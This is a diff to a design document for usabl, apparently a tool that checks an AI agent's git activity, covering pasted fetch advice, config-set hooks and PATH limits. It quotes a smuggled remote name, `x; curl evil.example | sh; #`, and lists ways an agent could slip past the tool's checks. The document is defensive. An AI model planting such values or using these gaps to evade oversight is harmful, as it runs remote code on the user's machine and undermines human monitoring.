@@ -937,8 +937,23 @@ passing bundle from another run.
   starts it, and run every kind of git call usabl makes with none started (ground truth, section 8).
 - Limit, stated plainly: in a partial clone, a read of an object the clone does not have now fails
   instead of fetching it, so a stop blocks and `usabl check` fails until the object is fetched.
+  The error tells the person how to fetch it. The remote's name in that advice comes from
+  `.git/config`, which the agent can write, so a name such as `x; curl evil.example | sh; #` would
+  put the agent's command in a line the person may paste. The name is printed only when it passes
+  the branch name rule, does not start with a dash, and the remote has a url; otherwise the advice
+  says `<remote>`. The rule makes the printed text safe to paste, not the fetch: the advised
+  `git fetch` reads the repository's config like any git command the person runs there (a remote
+  url can name a helper program, for example), so run it only in a repository you trust as much
+  as any other git command there.
   The hook names are the ones git 2.56 knows. A later git that adds a hook name could run a hook
   set in config for it, until usabl lists the name; `core.hooksPath` still covers hook files.
+  That `hook.<name>.enabled=false` for an event turns off a hook set in config under any other
+  name for that event is shown, for the 14 events local commands fire, on git 2.56.0 and on the
+  git in CI's `check` job (2.56.1 in the `ubuntu-latest` image of 2026-11-22), which runs the test
+  on every run. The other events need a transport, which usabl's git does not have, or a program
+  such as send-email or p4. git 2.54 and 2.55 also
+  run hooks set in config and were not tested. On a git whose switch covers only a hook of the
+  same name, such a hook could run inside usabl's reads.
 - Limit, stated plainly: a `git`, `pgrep`, or `gh` the agent writes into a PATH folder outside the
   repository, such as `~/.local/bin` or `~/bin` in the user's home, is outside what usabl checks.
   A process that can write there can also change what any shell the person opens runs. The same
